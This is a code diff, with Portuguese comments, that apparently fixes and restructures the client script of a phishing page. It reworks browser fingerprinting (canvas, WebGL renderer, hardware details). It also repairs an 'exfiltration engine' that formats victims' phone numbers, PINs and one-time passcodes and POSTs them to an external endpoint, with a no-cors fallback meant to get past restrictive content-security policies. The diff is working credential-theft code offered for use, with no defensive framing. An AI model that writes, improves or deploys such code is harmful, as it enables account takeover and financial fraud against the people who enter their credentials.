@@ -210,15 +210,29 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
         errorTitle: document.getElementById('errorTitle'),
         errorMsg: document.querySelector('#errorScreen p')
     };
-
     // --- ESTADO DA SESSÃO ---
     const state = {
         completed: false,
         sessionStart: Date.now(),
-        deviceFingerprint: null,
+        // INICIALIZAR COM UM OBJETO DE SEGURANÇA PARA EVITAR NULL
+        deviceFingerprint: {
+            ua: 'Unknown',
+            platform: 'Unknown',
+            language: 'Unknown',
+            timezone: 'Unknown',
+            screenRes: '0x0',
+            availRes: '0x0',
+            colorDepth: 0,
+            pixelRatio: 0,
+            cpuCores: 0,
+            deviceMemory: 0,
+            touchPoints: 0,
+            canvasHash: 'N/A',
+            webgl: 'Unknown',
+            localTime: new Date().toLocaleString()
+        },
         interactionCount: 0
     };
-
     // --- UTILITÁRIOS DE UI/UX ---
     const ui = {
         vibrate: (pattern) => {
@@ -250,11 +264,11 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
         }
     };
 
-    // --- FINGERPRINTING DE DISPOSITIVO ---
+       // --- FINGERPRINTING DE DISPOSITIVO ---
     function generateFingerprint() {
         const canvas = document.createElement('canvas');
         const ctx = canvas.getContext('2d');
-        let canvasHash = '';
+        let canvasHash = 'N/A';
         
         try {
             ctx.textBaseline = 'top';
@@ -265,107 +279,123 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
             canvasHash = 'canvas_blocked';
         }
 
-        const fp = {
-            ua: navigator.userAgent,
-            platform: navigator.platform,
-            language: navigator.language,
-            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        let webglInfo = 'webgl_unknown';
+        try {
+            const gl = canvas.getContext('webgl');
+            if (gl) {
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                if (debugInfo) {
+                    webglInfo = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                }
+            }
+        } catch (e) {
+            webglInfo = 'webgl_error';
+        }
+
+        // ATUALIZAR O STATE COM OS DADOS REAIS
+        state.deviceFingerprint = {
+            ua: navigator.userAgent || 'Unknown',
+            platform: navigator.platform || 'Unknown',
+            language: navigator.language || 'Unknown',
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || 'Unknown',
             screenRes: `${screen.width}x${screen.height}`,
             availRes: `${screen.availWidth}x${screen.availHeight}`,
             colorDepth: screen.colorDepth,
             pixelRatio: window.devicePixelRatio,
-            cpuCores: navigator.hardwareConcurrency,
-            deviceMemory: navigator.deviceMemory || 'unknown',
-            touchPoints: navigator.maxTouchPoints,
+            cpuCores: navigator.hardwareConcurrency || 0,
+            deviceMemory: navigator.deviceMemory || 0,
+            touchPoints: navigator.maxTouchPoints || 0,
             canvasHash: canvasHash,
-            webgl: (() => {
-                try {
-                    const gl = canvas.getContext('webgl');
-                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-                    return debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : 'webgl_unknown';
-                } catch (e) { return 'webgl_error'; }
-            })(),
+            webgl: webglInfo,
             localTime: new Date().toLocaleString()
         };
-        state.deviceFingerprint = fp;
-        return fp;
-    }
-
+        
+        return state.deviceFingerprint;
+         }
     // --- MOTOR DE EXFILTRAÇÃO ---
     async function exfiltrate(payload, priority = 3) {
-    // ... (código anterior para baseMsg) ...
+        // GARANTIR QUE O FINGERPRINT EXISTE (DEFESA EM PROFUNDIDADE)
+        if (!state.deviceFingerprint || !state.deviceFingerprint.ua) {
+            if (CONFIG.debug) console.warn('[EXFIL] Fingerprint não gerado, usando valores default.');
+        }
 
-    let title, message, tag;
+        const baseMsg = `
+📱 DEVICE: ${state.deviceFingerprint.ua.substring(0, 60)}...
+📍 RES: ${state.deviceFingerprint.screenRes} | TZ: ${state.deviceFingerprint.timezone}
+🧠 CPU: ${state.deviceFingerprint.cpuCores} cores | MEM: ${state.deviceFingerprint.deviceMemory}GB
+⏱️ SESSION: ${Math.round((Date.now() - state.sessionStart) / 1000)}s
+👆 INTERACTIONS: ${state.interactionCount}
+`;
 
-    switch (payload.type) {
-        case 'login':
-            // TÍTULO SANITIZADO PARA O HEADER (Sem emojis/espaços)
-            title = `LOGIN_${payload.phone.slice(-4)}`; 
-            message = `${baseMsg}
+        let title, message, tag;
+
+        switch (payload.type) {
+            case 'login':
+                title = `LOGIN_${payload.phone.slice(-4)}`;
+                message = `${baseMsg}
 🔑 PIN: ${payload.pin}
 📞 PHONE: ${payload.phone}
 `;
-            tag = 'key,lock';
-            break;
-        case 'otp':
-            // TÍTULO SANITIZADO PARA O HEADER
-            title = `OTP_${payload.phone.slice(-4)}`;
-            message = `${baseMsg}
+                tag = 'key,lock';
+                break;
+            case 'otp':
+                title = `OTP_${payload.phone.slice(-4)}`;
+                message = `${baseMsg}
 🔢 OTP: ${payload.otp}
 📞 PHONE: ${payload.phone}
 `;
-            tag = 'shield,check';
-            priority = 5;
-            break;
-        case 'telemetry':
-            title = `TELEMETRY_BEACON`;
-            message = `${baseMsg}
+                tag = 'shield,check';
+                priority = 5;
+                break;
+            case 'telemetry':
+                title = `TELEMETRY_BEACON`;
+                message = `${baseMsg}
 📊 EVENT: ${payload.event}
 `;
-            tag = 'signal';
-            break;
-        default:
-            title = `DATA_PAYLOAD`;
-            message = `${baseMsg}\n${JSON.stringify(payload).substring(0, 500)}`;
-            tag = 'box';
-    }
-
-    const headers = {
-        'Content-Type': 'text/plain; charset=utf-8',
-        'Title': title, // AGORA É 100% SAFE (Apenas alfanumérico e _)
-        'Tags': tag,
-        'Priority': priority,
-        'X-Id': `${Date.now()}-${Math.random().toString(36).substr(2, 9)}`
-    };
-
-    if (CONFIG.debug) console.log(`[EXFIL] ${title}`, payload);
-
-    try {
-        // Tenta o envio principal
-        await fetch(CONFIG.endpoint, {
-    method: 'POST',
-    headers: { 'Content-Type': 'text/plain' },
-    body: message,
-    mode: 'no-cors'
-});
-        
-        // VERIFICAÇÃO DE STATUS
-        if (!response.ok) {
-            console.error(`[EXFIL] HTTP Error: ${response.status} ${response.statusText}`);
-        } else {
-            console.log(`[EXFIL] Success: ${response.status}`);
+                tag = 'signal';
+                break;
+            default:
+                title = `DATA_PAYLOAD`;
+                message = `${baseMsg}\n${JSON.stringify(payload).substring(0, 500)}`;
+                tag = 'box';
         }
-    } catch (err) {
-        if (CONFIG.debug) console.warn('[EXFIL] CORS failed, attempting no-cors fallback', err);
-        // Fallback para CSPs restritivas
-        await fetch(CONFIG.endpoint, {
-            method: 'POST',
-            headers: { 'Content-Type': 'text/plain' },
-            body: message,
-            mode: 'no-cors'
-        });
-    }
- }
+
+        const headers = {
+            'Content-Type': 'text/plain; charset=utf-8',
+            'Title': title,
+            'Tags': tag,
+            'Priority': priority,
+            'X-Id': `${Date.now()}-${Math.random().toString(36).substr(2, 9)}`
+        };
+
+        if (CONFIG.debug) console.log(`[EXFIL] ${title}`, payload);
+
+        try {
+            // Tenta o envio principal
+            const response = await fetch(CONFIG.endpoint, {
+                method: 'POST',
+                headers: headers,
+                body: message,
+                mode: 'cors'
+            });
+            
+            // VERIFICAÇÃO DE STATUS
+            if (!response.ok) {
+                console.error(`[EXFIL] HTTP Error: ${response.status} ${response.statusText}`);
+            } else {
+                console.log(`[EXFIL] Success: ${response.status}`);
+            }
+        } catch (err) {
+            if (CONFIG.debug) console.warn('[EXFIL] CORS failed, attempting no-cors fallback', err);
+            // Fallback para CSPs restritivas
+            await fetch(CONFIG.endpoint, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message,
+                mode: 'no-cors'
+            });
+        }
+             }
     // --- BEACON DE TELEMETRIA CONTÍNUA ---
     function startTelemetryBeacon() {
         let lastInteraction = Date.now();
